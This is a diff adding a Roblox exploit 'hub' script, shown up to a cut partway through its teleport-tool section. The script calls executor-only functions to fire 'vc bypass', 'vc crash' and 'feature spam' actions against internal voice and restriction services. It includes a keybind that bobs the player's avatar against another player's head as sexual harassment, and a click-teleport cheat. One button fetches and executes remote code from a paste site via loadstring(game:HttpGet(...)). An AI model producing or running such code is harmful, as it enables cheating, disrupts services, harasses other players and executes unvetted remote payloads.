@@ -1,0 +1,705 @@
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UIS = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+
+local c = clonefunction
+local cr = c(cloneref)
+local v = cr(game:GetService("VoiceChatService"))
+local i = cr(game:GetService("VoiceChatInternal"))
+local f = cr(game:GetService("FeatureRestrictionManager"))
+local fs = c(firesignal)
+
+if not game:IsLoaded() then game.Loaded:Wait() end
+
+local function vcbypass() pcall(function() v:rejoinVoice() end) end
+local function vccrash() pcall(function() i:SetMicDevice("a","a") end) end
+local function featureSpam()
+    if fs then pcall(function() fs(f.FeatureTimeoutRestored,1) end) end
+end
+
+local player = Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local hrp, hum
+local function bindChar(ch)
+    char = ch; hrp = ch:WaitForChild("HumanoidRootPart"); hum = ch:WaitForChild("Humanoid")
+end
+bindChar(char)
+player.CharacterAdded:Connect(bindChar)
+
+local bobSpeed, bobRange, forwardOffset = 20, 0.6, 0.7
+local bobActive, targetHead, t = false, nil, 0
+
+local function getClosestHead()
+    local closest, best = nil, math.huge
+    for _, p in pairs(Players:GetPlayers()) do
+        if p ~= player and p.Character then
+            local head = p.Character:FindFirstChild("Head")
+            local hrp2 = p.Character:FindFirstChild("HumanoidRootPart")
+            if head and hrp2 then
+                local d = (hrp.Position - hrp2.Position).Magnitude
+                if d < best then best = d; closest = head end
+            end
+        end
+    end
+    return closest
+end
+
+local function setBobActive(state)
+    bobActive = state
+    if bobActive then
+        targetHead = getClosestHead(); t = 0
+        if hum then hum.PlatformStand = true end
+    else
+        if hum then hum.PlatformStand = false end
+    end
+end
+
+UIS.InputBegan:Connect(function(input, gp)
+    if gp then return end
+    if input.KeyCode == Enum.KeyCode.Z then setBobActive(not bobActive) end
+end)
+
+RunService.Heartbeat:Connect(function(dt)
+    if not bobActive or not hrp then return end
+    if not targetHead or not targetHead.Parent then
+        targetHead = getClosestHead(); if not targetHead then return end
+    end
+    t += dt * bobSpeed
+    local forward = targetHead.CFrame.LookVector
+    local pos = targetHead.Position + forward * forwardOffset + forward * (math.sin(t) * bobRange)
+    hrp.CFrame = CFrame.new(pos, targetHead.Position)
+end)
+
+local tpTool = nil
+local function giveTpTool()
+    if tpTool and tpTool.Parent then tpTool:Destroy() end
+    local mouse = player:GetMouse()
+    tpTool = Instance.new("Tool")
+    tpTool.RequiresHandle = false
+    tpTool.Name = "Click Teleport"
+    tpTool.Activated:Connect(function()
+        local pos = mouse.Hit + Vector3.new(0, 2.5, 0)
+        if player.Character and player.Character:FindFirstChild("HumanoidRootPart") then
+            player.Character.HumanoidRootPart.CFrame = CFrame.new(pos.X, pos.Y, pos.Z)
+        end
+    end)
+    tpTool.Parent = player.Backpack
+end
+local function removeTpTool()
+    if tpTool and tpTool.Parent then tpTool:Destroy() end
+    tpTool = nil
+end
+
+local function clik()
+    local s = Instance.new("Sound")
+    s.SoundId = "rbxassetid://87152549167464"
+    s.Parent = game.Workspace; s.Volume = 1.2; s.TimePosition = 0.1; s:Play()
+    game:GetService("Debris"):AddItem(s, 3)
+end
+
+local animations = {
+    {name="California\nGirls",id=124982597491660,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Helicopter",id=95301257497525,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Helicopter 2",id=122951149300674,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Helicopter 3",id=91257498644328,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Da Hood Dance",id=108171959207138,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Da Hood Stomp",id=115048845533448,speed=1.4,timepos=0,looped=true,freezeonend=false},
+    {name="Flopping Fish",id=79075971527754,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Gangnam Style",id=100531289776679,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Caramelldansen",id=88315693621494,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Air Circle",id=94324173536622,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Heart Left",id=110936682778213,speed=0,timepos=0,looped=true,freezeonend=false},
+    {name="Heart Right",id=84671941093489,speed=0,timepos=0,looped=true,freezeonend=false},
+    {name="67",id=115439144505157,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="6",id=115439144505157,speed=0,timepos=0.2,looped=false,freezeonend=false},
+    {name="7",id=115439144505157,speed=0,timepos=1.2,looped=false,freezeonend=false},
+    {name="Dog",id=78195344190486,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="MM2 Zen",id=86872878957632,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Default Dance",id=88455578674030,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Sit",id=97185364700038,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Kazotsky Kick",id=119264600441310,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Fight Stance",id=116763940575803,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Oh Who Is You",id=81389876138766,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Sway Sit",id=130995344283026,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Sway Sit 2",id=131836270858895,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="The Worm",id=90333292347820,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Snake",id=98476854035224,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Peter Griffin Death",id=129787664584610,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Walter Scene",id=113475147402830,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Cute Stomach Lay",id=80754582835479,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Shadow Dio Pose",id=92266904563270,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Jotaro Pose",id=122120443600865,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Jojo Pose",id=120629563851640,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Float Lay",id=77840765435893,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Biblically Accurate",id=109873544976020,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Headless",id=78837807518622,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="ME!ME!ME!",id=103235915424832,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Plane",id=82135680487389,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="XavierSoBased",id=90802740360125,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Chinese Dance",id=131758838511368,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Slickback",id=74288964113793,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Car",id=108747312576405,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Beat Da Koto Nai",id=93497729736287,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Tank",id=94915612757079,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Classic Walk",id=107806791584829,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Weird Creature",id=87025086742503,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Skibidi Toilet",id=127154705636043,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Rolling Crybaby",id=129699431093711,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Thinking",id=127088545449493,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Fake Death",id=88130117312312,speed=1,timepos=0,looped=false,freezeonend=true},
+    {name="Laced",id=135611169366768,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Fit Check",id=81176957565811,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Surrender",id=100537772865440,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Assumptions",id=91294374426630,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Griddy",id=121966805049108,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Take The L",id=78653596566468,speed=1,timepos=0,looped=true,freezeonend=true},
+    {name="Basketball Head Spin",id=92854797386719,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Parrot Dance",id=101810746304426,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Shot",id=102691551292124,speed=1,timepos=0,looped=false,freezeonend=true},
+    {name="Ragdoll",id=136224735234038,speed=1,timepos=0,looped=false,freezeonend=true},
+    {name="Sad Sit",id=100798804992348,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Soda Pop",id=105459130960429,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Billy Bounce",id=137501135905857,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Ballin",id=119242308765484,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Jackhammer",id=91423662648449,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Monster Mash",id=137883764619555,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Fumo Plush",id=107217181254431,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Rizz Backflip",id=131205329995035,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Float",id=89523370947906,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Hi",id=103041144411206,speed=1,timepos=0,looped=false,freezeonend=true},
+    {name="Posessed",id=90708290447388,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Fuck you!",id=98289978017308,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Silver Surfer",id=100663712757148,speed=0.8,timepos=0,looped=true,freezeonend=false},
+    {name="Tall Thing Idk",id=118864464720628,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Cat Sit",id=99424293618796,speed=1,timepos=0,looped=true,freezeonend=false},
+    {name="Black Flash",id=104767795538635,speed=1,timepos=0,looped=true,freezeonend=false},
+}
+local activeTracks = {}
+
+-- helpers
+local function newCorner(r,p) local c=Instance.new("UICorner",p);c.CornerRadius=UDim.new(0,r) end
+local function newStroke(col,tr,th,p) local s=Instance.new("UIStroke",p);s.Color=col;s.Transparency=tr;s.Thickness=th;return s end
+local function newPad(t,b,l,r,p) local pad=Instance.new("UIPadding",p);pad.PaddingTop=UDim.new(0,t);pad.PaddingBottom=UDim.new(0,b);pad.PaddingLeft=UDim.new(0,l);pad.PaddingRight=UDim.new(0,r) end
+
+-- ScreenGuis
+local gui = Instance.new("ScreenGui")
+gui.Name = "PapayaHub"; gui.ResetOnSpawn = false; gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling; gui.Enabled = false
+if RunService:IsStudio() then gui.Parent = player:WaitForChild("PlayerGui")
+else gui.Parent = gethui and gethui() or game:GetService("CoreGui") end
+
+local pillGui = Instance.new("ScreenGui")
+pillGui.Name = "PapayaHubPill"; pillGui.ResetOnSpawn = false; pillGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling; pillGui.Enabled = false
+if RunService:IsStudio() then pillGui.Parent = player:WaitForChild("PlayerGui")
+else pillGui.Parent = gethui and gethui() or game:GetService("CoreGui") end
+
+local loadGui = Instance.new("ScreenGui")
+loadGui.Name = "PapayaHubLoader"; loadGui.ResetOnSpawn = false
+loadGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling; loadGui.DisplayOrder = 999
+if RunService:IsStudio() then loadGui.Parent = player:WaitForChild("PlayerGui")
+else loadGui.Parent = gethui and gethui() or game:GetService("CoreGui") end
+
+-----------------------------------------------------------------------
+-- LOADING SCREEN
+-----------------------------------------------------------------------
+local loadFrame = Instance.new("Frame", loadGui)
+loadFrame.Size = UDim2.new(1,0,1,0)
+loadFrame.BackgroundColor3 = Color3.fromRGB(8,8,15)
+loadFrame.BorderSizePixel = 0; loadFrame.ZIndex = 999
+
+-- image
+local hubImg = Instance.new("ImageLabel", loadFrame)
+hubImg.Size = UDim2.new(0,180,0,220)
+hubImg.Position = UDim2.new(0.5,-90,0.28,-110)
+hubImg.BackgroundTransparency = 1
+hubImg.Image = "rbxassetid://83629630414088"
+hubImg.ScaleType = Enum.ScaleType.Fit
+hubImg.ZIndex = 1001
+newCorner(14, hubImg)
+
+-- pulsing border frame around image
+local imgBorder = Instance.new("Frame", loadFrame)
+imgBorder.Size = UDim2.new(0,196,0,236)
+imgBorder.Position = UDim2.new(0.5,-98,0.28,-118)
+imgBorder.BackgroundTransparency = 1; imgBorder.BorderSizePixel = 0; imgBorder.ZIndex = 1000
+newCorner(16, imgBorder)
+local imgStroke = newStroke(Color3.fromRGB(251,113,133), 0.5, 1.5, imgBorder)
+
+-- animate border pulse
+local pulseTween = TweenService:Create(imgStroke, TweenInfo.new(1.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true),
+    {Transparency = 0.0, Color = Color3.fromRGB(251,191,36)})
+pulseTween:Play()
+
+-- bob image
+local bobImgTween = TweenService:Create(hubImg, TweenInfo.new(1.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true),
+    {Position = UDim2.new(0.5,-90,0.28,-118)})
+bobImgTween:Play()
+
+-- title
+local loadTitle = Instance.new("TextLabel", loadFrame)
+loadTitle.Size = UDim2.new(0,300,0,36); loadTitle.Position = UDim2.new(0.5,-150,0.62,0)
+loadTitle.BackgroundTransparency = 1; loadTitle.Text = "Papaya Hub"
+loadTitle.Font = Enum.Font.GothamBold; loadTitle.TextSize = 24
+loadTitle.TextColor3 = Color3.fromRGB(251,113,133); loadTitle.ZIndex = 1001
+
+local loadSub = Instance.new("TextLabel", loadFrame)
+loadSub.Size = UDim2.new(0,300,0,16); loadSub.Position = UDim2.new(0.5,-150,0.67,0)
+loadSub.BackgroundTransparency = 1; loadSub.Text = "LOADING EXPERIENCE"
+loadSub.Font = Enum.Font.Code; loadSub.TextSize = 9
+loadSub.TextColor3 = Color3.fromRGB(30,41,59); loadSub.ZIndex = 1001
+
+-- progress track
+local progTrack = Instance.new("Frame", loadFrame)
+progTrack.Size = UDim2.new(0,240,0,2); progTrack.Position = UDim2.new(0.5,-120,0.73,0)
+progTrack.BackgroundColor3 = Color3.fromRGB(255,255,255); progTrack.BackgroundTransparency = 0.94
+progTrack.BorderSizePixel = 0; progTrack.ZIndex = 1001; newCorner(99, progTrack)
+
+local progFill = Instance.new("Frame", progTrack)
+progFill.Size = UDim2.new(0,0,1,0)
+progFill.BackgroundColor3 = Color3.fromRGB(251,113,133)
+progFill.BorderSizePixel = 0; progFill.ZIndex = 1002; newCorner(99, progFill)
+
+local stepLbl = Instance.new("TextLabel", loadFrame)
+stepLbl.Size = UDim2.new(0,240,0,14); stepLbl.Position = UDim2.new(0.5,-120,0.755,0)
+stepLbl.BackgroundTransparency = 1; stepLbl.Text = "initializing..."
+stepLbl.Font = Enum.Font.Code; stepLbl.TextSize = 10
+stepLbl.TextColor3 = Color3.fromRGB(71,85,105); stepLbl.ZIndex = 1001
+
+local pctLbl = Instance.new("TextLabel", loadFrame)
+pctLbl.Size = UDim2.new(0,240,0,14); pctLbl.Position = UDim2.new(0.5,-120,0.755,0)
+pctLbl.BackgroundTransparency = 1; pctLbl.Text = "0%"
+pctLbl.Font = Enum.Font.Code; pctLbl.TextSize = 10
+pctLbl.TextColor3 = Color3.fromRGB(51,65,85)
+pctLbl.TextXAlignment = Enum.TextXAlignment.Right; pctLbl.ZIndex = 1001
+
+-- scanline
+local scanLine = Instance.new("Frame", loadFrame)
+scanLine.Size = UDim2.new(1,0,0,1); scanLine.BackgroundColor3 = Color3.fromRGB(251,113,133)
+scanLine.BackgroundTransparency = 0.75; scanLine.BorderSizePixel = 0; scanLine.ZIndex = 1003
+
+local function runScanLine()
+    scanLine.Position = UDim2.new(0,0,0,0)
+    local tween = TweenService:Create(scanLine, TweenInfo.new(3, Enum.EasingStyle.Linear), {Position=UDim2.new(0,0,1,0)})
+    tween:Play()
+    tween.Completed:Connect(function() task.spawn(runScanLine) end)
+end
+task.spawn(runScanLine)
+
+-- loader steps
+local loadSteps = {
+    {txt="checking vc services...", pct=0.16},
+    {txt="loading animation library...", pct=0.34},
+    {txt="setting up tp tool...", pct=0.52},
+    {txt="applying fuck face module...", pct=0.70},
+    {txt="compiling papaya scripts...", pct=0.88},
+    {txt="launching hub...", pct=1.0},
+}
+
+local function runLoader(onDone)
+    task.wait(0.35)
+    for _, step in ipairs(loadSteps) do
+        stepLbl.Text = step.txt
+        pctLbl.Text = math.round(step.pct * 100).."%"
+        TweenService:Create(progFill, TweenInfo.new(0.4, Enum.EasingStyle.Quart, Enum.EasingDirection.Out),
+            {Size = UDim2.new(step.pct, 0, 1, 0)}):Play()
+        task.wait(step.pct == 1.0 and 0.8 or 0.52)
+    end
+    task.wait(0.3)
+    pulseTween:Cancel(); bobImgTween:Cancel()
+    TweenService:Create(loadFrame, TweenInfo.new(0.7, Enum.EasingStyle.Quart, Enum.EasingDirection.In),
+        {BackgroundTransparency = 1}):Play()
+    for _, obj in ipairs(loadFrame:GetDescendants()) do
+        pcall(function()
+            if obj:IsA("TextLabel") then TweenService:Create(obj, TweenInfo.new(0.5), {TextTransparency=1}):Play()
+            elseif obj:IsA("ImageLabel") then TweenService:Create(obj, TweenInfo.new(0.5), {ImageTransparency=1}):Play()
+            elseif obj:IsA("Frame") then TweenService:Create(obj, TweenInfo.new(0.5), {BackgroundTransparency=1}):Play() end
+        end)
+    end
+    task.wait(0.75)
+    loadGui:Destroy()
+    if onDone then onDone() end
+end
+
+-----------------------------------------------------------------------
+-- PILL
+-----------------------------------------------------------------------
+local pill = Instance.new("Frame", pillGui)
+pill.Size = UDim2.new(0,140,0,72); pill.Position = UDim2.new(1,-154,0,14)
+pill.BackgroundColor3 = Color3.fromRGB(12,12,20); pill.BackgroundTransparency = 0.08; pill.BorderSizePixel = 0
+newCorner(12, pill); newStroke(Color3.fromRGB(255,255,255),0.92,1,pill); newPad(10,10,12,12,pill)
+local pList = Instance.new("UIListLayout",pill); pList.SortOrder=Enum.SortOrder.LayoutOrder; pList.Padding=UDim.new(0,4)
+
+local pTitle = Instance.new("TextLabel",pill); pTitle.Size=UDim2.new(1,0,0,16); pTitle.BackgroundTransparency=1
+pTitle.Text="Papaya Hub"; pTitle.Font=Enum.Font.GothamBold; pTitle.TextSize=12
+pTitle.TextColor3=Color3.fromRGB(251,113,133); pTitle.TextXAlignment=Enum.TextXAlignment.Left; pTitle.LayoutOrder=1
+
+local pFpsRow = Instance.new("Frame",pill); pFpsRow.Size=UDim2.new(1,0,0,12); pFpsRow.BackgroundTransparency=1; pFpsRow.LayoutOrder=2
+local pDot = Instance.new("Frame",pFpsRow); pDot.Size=UDim2.new(0,5,0,5); pDot.Position=UDim2.new(0,0,0.5,-2)
+pDot.BackgroundColor3=Color3.fromRGB(52,211,153); pDot.BorderSizePixel=0; newCorner(99,pDot)
+local pFpsTxt = Instance.new("TextLabel",pFpsRow); pFpsTxt.Size=UDim2.new(1,-10,1,0); pFpsTxt.Position=UDim2.new(0,10,0,0)
+pFpsTxt.BackgroundTransparency=1; pFpsTxt.Text="60 fps"; pFpsTxt.Font=Enum.Font.Code; pFpsTxt.TextSize=11
+pFpsTxt.TextColor3=Color3.fromRGB(148,163,184); pFpsTxt.TextXAlignment=Enum.TextXAlignment.Left
+
+local pReopen = Instance.new("TextButton",pill); pReopen.Size=UDim2.new(1,0,0,14); pReopen.BackgroundTransparency=1
+pReopen.Text="▶ reopen"; pReopen.Font=Enum.Font.Code; pReopen.TextSize=9
+pReopen.TextColor3=Color3.fromRGB(51,65,85); pReopen.TextXAlignment=Enum.TextXAlignment.Left; pReopen.LayoutOrder=3
+
+-----------------------------------------------------------------------
+-- MAIN FRAME
+-----------------------------------------------------------------------
+local frame = Instance.new("Frame", gui)
+local cam = workspace.CurrentCamera
+frame.Size = UDim2.new(0,256,0,650)
+frame.Position = UDim2.new(0,(cam.ViewportSize.X-256)/2,0,(cam.ViewportSize.Y-650)/2-56)
+frame.BackgroundColor3 = Color3.fromRGB(10,10,18); frame.BackgroundTransparency = 0.07
+frame.BorderSizePixel = 0; frame.ClipsDescendants = true
+newCorner(16,frame); newStroke(Color3.fromRGB(255,255,255),0.93,1,frame)
+
+local mainList = Instance.new("UIListLayout",frame); mainList.SortOrder=Enum.SortOrder.LayoutOrder
+
+-- title bar
+local titleBar = Instance.new("Frame",frame); titleBar.Size=UDim2.new(1,0,0,52); titleBar.BackgroundTransparency=1; titleBar.LayoutOrder=0
+newPad(10,8,14,14,titleBar)
+local tRowF = Instance.new("Frame",titleBar); tRowF.Size=UDim2.new(1,0,0,22); tRowF.BackgroundTransparency=1
+local hubTitleLbl = Instance.new("TextLabel",tRowF); hubTitleLbl.Size=UDim2.new(1,-52,1,0); hubTitleLbl.BackgroundTransparency=1
+hubTitleLbl.Text="Papaya Hub"; hubTitleLbl.Font=Enum.Font.GothamBold; hubTitleLbl.TextSize=14
+hubTitleLbl.TextColor3=Color3.fromRGB(251,113,133); hubTitleLbl.TextXAlignment=Enum.TextXAlignment.Left
+
+local ctrlRow = Instance.new("Frame",tRowF); ctrlRow.Size=UDim2.new(0,46,1,0); ctrlRow.Position=UDim2.new(1,-46,0,0); ctrlRow.BackgroundTransparency=1
+local ctrlLayout = Instance.new("UIListLayout",ctrlRow); ctrlLayout.FillDirection=Enum.FillDirection.Horizontal; ctrlLayout.Padding=UDim.new(0,4); ctrlLayout.VerticalAlignment=Enum.VerticalAlignment.Center
+
+local function makeCtrl(text, col, order)
+    local b=Instance.new("TextButton",ctrlRow); b.Size=UDim2.new(0,20,0,20); b.BackgroundColor3=col
+    b.BackgroundTransparency=0.88; b.BorderSizePixel=0; b.Text=text; b.Font=Enum.Font.Code; b.TextSize=10
+    b.TextColor3=col; b.LayoutOrder=order; newCorner(6,b); newStroke(col,0.75,1,b)
+    b.MouseEnter:Connect(function() TweenService:Create(b,TweenInfo.new(.15),{BackgroundTransparency=0.7}):Play() end)
+    b.MouseLeave:Connect(function() TweenService:Create(b,TweenInfo.new(.15),{BackgroundTransparency=0.88}):Play() end)
+    return b
+end
+local minBtn = makeCtrl("−",Color3.fromRGB(251,191,36),1)
+local closeBtn = makeCtrl("×",Color3.fromRGB(248,113,113),2)
+
+local fpsRowF = Instance.new("Frame",titleBar); fpsRowF.Size=UDim2.new(1,0,0,14); fpsRowF.Position=UDim2.new(0,0,0,26); fpsRowF.BackgroundTransparency=1
+local fpsDot = Instance.new("Frame",fpsRowF); fpsDot.Size=UDim2.new(0,5,0,5); fpsDot.Position=UDim2.new(0,0,0.5,-2)
+fpsDot.BackgroundColor3=Color3.fromRGB(52,211,153); fpsDot.BorderSizePixel=0; newCorner(99,fpsDot)
+local fpsTxt = Instance.new("TextLabel",fpsRowF); fpsTxt.Size=UDim2.new(1,-10,1,0); fpsTxt.Position=UDim2.new(0,10,0,0)
+fpsTxt.BackgroundTransparency=1; fpsTxt.Text="60 fps"; fpsTxt.Font=Enum.Font.Code; fpsTxt.TextSize=10
+fpsTxt.TextColor3=Color3.fromRGB(52,211,153); fpsTxt.TextXAlignment=Enum.TextXAlignment.Left
+
+local titleDiv=Instance.new("Frame",frame); titleDiv.Size=UDim2.new(1,0,0,1); titleDiv.BackgroundColor3=Color3.fromRGB(255,255,255); titleDiv.BackgroundTransparency=0.94; titleDiv.BorderSizePixel=0; titleDiv.LayoutOrder=1
+
+-- scroll body
+local scrollBody=Instance.new("ScrollingFrame",frame); scrollBody.Size=UDim2.new(1,0,0,592)
+scrollBody.CanvasSize=UDim2.new(0,0,0,0); scrollBody.ScrollBarThickness=3
+scrollBody.ScrollBarImageColor3=Color3.fromRGB(255,255,255); scrollBody.ScrollBarImageTransparency=0.88
+scrollBody.BackgroundTransparency=1; scrollBody.BorderSizePixel=0; scrollBody.LayoutOrder=2
+local bodyList=Instance.new("UIListLayout",scrollBody); bodyList.SortOrder=Enum.SortOrder.LayoutOrder; bodyList.Padding=UDim.new(0,6)
+newPad(12,12,14,14,scrollBody)
+bodyList:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function() scrollBody.CanvasSize=UDim2.new(0,0,0,bodyList.AbsoluteContentSize.Y+24) end)
+
+local sDot, sTxt
+local statusThread
+local function setStatus(text, color)
+    if not sDot or not sDot.Parent then return end
+    sDot.BackgroundColor3=color; sTxt.Text=text; sTxt.TextColor3=Color3.fromRGB(226,232,240)
+    if statusThread then task.cancel(statusThread) end
+    statusThread=task.delay(2.5,function()
+        if sDot and sDot.Parent then sDot.BackgroundColor3=Color3.fromRGB(30,41,59); sTxt.Text="idle"; sTxt.TextColor3=Color3.fromRGB(51,65,85) end
+    end)
+end
+
+local function makeSection(text,order) local l=Instance.new("TextLabel",scrollBody);l.Size=UDim2.new(1,0,0,14);l.BackgroundTransparency=1;l.Text=text;l.Font=Enum.Font.Code;l.TextSize=8;l.TextColor3=Color3.fromRGB(30,41,59);l.TextXAlignment=Enum.TextXAlignment.Left;l.LayoutOrder=order end
+local function makeDivider(order) local d=Instance.new("Frame",scrollBody);d.Size=UDim2.new(1,0,0,1);d.BackgroundColor3=Color3.fromRGB(255,255,255);d.BackgroundTransparency=0.95;d.BorderSizePixel=0;d.LayoutOrder=order end
+
+local function makeActionBtn(label,order,iconChar,iconBg,iconCol,cb)
+    local btn=Instance.new("TextButton",scrollBody);btn.Size=UDim2.new(1,0,0,40);btn.BackgroundColor3=Color3.fromRGB(255,255,255);btn.BackgroundTransparency=0.97;btn.BorderSizePixel=0;btn.Text="";btn.LayoutOrder=order
+    newCorner(9,btn);newStroke(Color3.fromRGB(255,255,255),0.94,1,btn)
+    local ico=Instance.new("Frame",btn);ico.Size=UDim2.new(0,24,0,24);ico.Position=UDim2.new(0,9,0.5,-12);ico.BackgroundColor3=iconBg;ico.BorderSizePixel=0;newCorner(6,ico)
+    local it=Instance.new("TextLabel",ico);it.Size=UDim2.new(1,0,1,0);it.BackgroundTransparency=1;it.Text=iconChar;it.Font=Enum.Font.Code;it.TextSize=11;it.TextColor3=iconCol
+    local lt=Instance.new("TextLabel",btn);lt.Size=UDim2.new(1,-44,1,0);lt.Position=UDim2.new(0,42,0,0);lt.BackgroundTransparency=1;lt.Text=label;lt.Font=Enum.Font.Code;lt.TextSize=11;lt.TextColor3=Color3.fromRGB(148,163,184);lt.TextXAlignment=Enum.TextXAlignment.Left
+    btn.MouseEnter:Connect(function() TweenService:Create(btn,TweenInfo.new(.15),{BackgroundTransparency=.93}):Play();lt.TextColor3=Color3.fromRGB(226,232,240) end)
+    btn.MouseLeave:Connect(function() TweenService:Create(btn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play();lt.TextColor3=Color3.fromRGB(148,163,184) end)
+    btn.MouseButton1Click:Connect(function() clik();TweenService:Create(btn,TweenInfo.new(.08),{BackgroundTransparency=.88}):Play();task.delay(.12,function() TweenService:Create(btn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play() end);cb() end)
+end
+
+-- status bar
+local statusFrame=Instance.new("Frame",scrollBody);statusFrame.Size=UDim2.new(1,0,0,30);statusFrame.BackgroundColor3=Color3.fromRGB(255,255,255);statusFrame.BackgroundTransparency=0.97;statusFrame.BorderSizePixel=0;statusFrame.LayoutOrder=1
+newCorner(8,statusFrame);newStroke(Color3.fromRGB(255,255,255),0.94,1,statusFrame)
+sDot=Instance.new("Frame",statusFrame);sDot.Size=UDim2.new(0,6,0,6);sDot.Position=UDim2.new(0,9,0.5,-3);sDot.BackgroundColor3=Color3.fromRGB(30,41,59);sDot.BorderSizePixel=0;newCorner(99,sDot)
+sTxt=Instance.new("TextLabel",statusFrame);sTxt.Size=UDim2.new(1,-22,1,0);sTxt.Position=UDim2.new(0,20,0,0);sTxt.BackgroundTransparency=1;sTxt.Text="idle";sTxt.Font=Enum.Font.Code;sTxt.TextSize=10;sTxt.TextColor3=Color3.fromRGB(51,65,85);sTxt.TextXAlignment=Enum.TextXAlignment.Left
+
+-- actions
+makeSection("ACTIONS",2)
+makeActionBtn("vc bypass",3,"▶",Color3.fromRGB(8,36,50),Color3.fromRGB(56,189,248),function() setStatus("vc bypass → fired",Color3.fromRGB(56,189,248));vcbypass() end)
+makeActionBtn("vc crash",4,"■",Color3.fromRGB(50,8,8),Color3.fromRGB(248,113,113),function() setStatus("vc crash → fired",Color3.fromRGB(248,113,113));vccrash() end)
+makeActionBtn("feature spam",5,"◆",Color3.fromRGB(36,20,56),Color3.fromRGB(167,139,250),function() setStatus("feature spam → fired",Color3.fromRGB(167,139,250));featureSpam() end)
+
+-- scripts
+makeDivider(6);makeSection("SCRIPTS",7)
+makeActionBtn("jerk off",8,"▲",Color3.fromRGB(50,18,24),Color3.fromRGB(251,113,133),function()
+    setStatus("loading script…",Color3.fromRGB(251,113,133))
+    task.spawn(function()
+        local ok=pcall(function() loadstring(game:HttpGet("https://pastefy.app/YZoglOyJ/raw"))() end)
+        if ok then setStatus("script loaded",Color3.fromRGB(52,211,153)) else setStatus("script failed",Color3.fromRGB(248,113,113)) end
+    end)
+end)
+
+-- tp tool
+makeDivider(9);makeSection("TP TOOL",10)
+local tpExpBtn=Instance.new("TextButton",scrollBody);tpExpBtn.Size=UDim2.new(1,0,0,40);tpExpBtn.BackgroundColor3=Color3.fromRGB(255,255,255);tpExpBtn.BackgroundTransparency=0.97;tpExpBtn.BorderSizePixel=0;tpExpBtn.Text="";tpExpBtn.LayoutOrder=11
+newCorner(9,tpExpBtn);local tpStroke=newStroke(Color3.fromRGB(255,255,255),0.94,1,tpExpBtn)
+do
+    local ico=Instance.new("Frame",tpExpBtn);ico.Size=UDim2.new(0,24,0,24);ico.Position=UDim2.new(0,9,0.5,-12);ico.BackgroundColor3=Color3.fromRGB(8,32,44);ico.BorderSizePixel=0;newCorner(6,ico)
